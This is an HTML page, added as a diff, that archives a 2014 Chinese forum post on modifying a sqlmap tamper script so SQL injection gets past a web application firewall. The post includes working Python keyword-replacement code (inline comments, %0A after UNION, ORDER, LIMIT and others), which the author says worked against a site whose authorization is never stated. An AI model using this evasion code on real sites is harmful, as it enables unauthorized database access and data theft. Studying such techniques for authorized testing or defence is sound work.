@@ -1,0 +1,155 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>关于sqlmap的tamper一点心得</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>关于sqlmap的tamper一点心得</h1>
+
+<div class="meta">
+
+作者：yuchan
+
+<br>
+
+发布时间：2014-07-03 11:13:42
+
+<br>
+
+浏览：7267
+
+&nbsp;&nbsp;
+
+评论：67
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">关于sqlmap的tamper一点心得</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2014-07-03 11:13:42</span>
+<span class="meta_comments"><a href="articles-27191.html#comments">67</a></span>
+                        <span class="meta_author"><a href="members-profile-4748.html" title="yuchan" rel="author" class="article-meta-data"><i class="fa fa-user"></i>yuchan</a></span>
+                        <span class="meta_eyes">7267</span>
+                        <span class="meta_thumbs_up">7</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+看到论坛里一些文章写过关于sqlmap的tamper的，也许是sqlmap太好用了的原因吧，不乏一些人去翻译搜集整理它的一些东西，有人就把tamper目录下面的所有脚本进行了搜集整理。还有做成excel表格方便查阅的。<br>
+&nbsp; &nbsp;&nbsp;&nbsp;前一段我在做一个站的时候，遇到了waf，防护还挺严，sqlmap跑不出来，手工测试发现很多关键字被过滤了，顺便研究了一下tamper下的脚本，可惜没有针对这个防火墙的。<br>
+&nbsp; &nbsp;&nbsp;&nbsp;经过测试，我只是需要将一些关键字替换掉，用burp当然可以，这是另一个神器了，可惜本人太懒，还是让sqlmap干舒服。发现tamper下有个concat2concatws.py这个脚本，大家先看下关键内容<br>
+&nbsp; &nbsp;<div id="code0"><pre><code>&nbsp;&nbsp;if payload: payload = payload.replace("CONCAT(", "CONCAT_WS(MID(CHAR(0),0,0),")</code></pre></div><br>
+&nbsp; &nbsp;&nbsp;&nbsp;这个是防止concat被过滤，将其替换成CONCAT_WS函数的，我就依葫芦画瓢，添加了我这个的关键字<br>
+&nbsp; &nbsp; <div id="code1"><pre><code> if payload:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;payload = payload.replace("CONCAT(", "CONCAT_WS(MID(CHAR(0),0,0),")<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;payload = payload.replace("ASCII(", "ASCII/**/(")<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;payload = payload.replace("VARCHAR(", "VARCHAR/**/(")<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;payload = payload.replace("CHR(", "CHR/**/(")<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;payload = payload.replace("(SELECT", "( SELECT")<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;payload = payload.replace("UNION", "UNION%0A")<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;payload = payload.replace("ORDER", "ORDER%0A")<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;payload = payload.replace("EXISTS", "EXISTS%0A")<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;payload = payload.replace("LIMIT", "LIMIT%0A")<br>
+&nbsp; &nbsp; return payload</code></pre></div><br>
+&nbsp; &nbsp;&nbsp; &nbsp; 实际看一下效果，见证奇迹的时刻到了！！！<br>
+&nbsp; &nbsp;&nbsp; &nbsp;<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/14070311012fb9f52521c63a40.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/14070311012fb9f52521c63a40.jpg" class="size-full visible animated" width="480px"></a></div><br>
+&nbsp; &nbsp; 上图是跑表的过程。<br>
+&nbsp; &nbsp; 上面只是绕过这个防火墙的部分语句，当然大家可以自己写py文件，也可以像我这样偷懒。这个只是替换只是抛砖引玉，希望大家都来晒晒自己的心得</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-4748.html"><span>yuchan</span></a><span class="posts">30篇文章</span><span class="posts">425篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
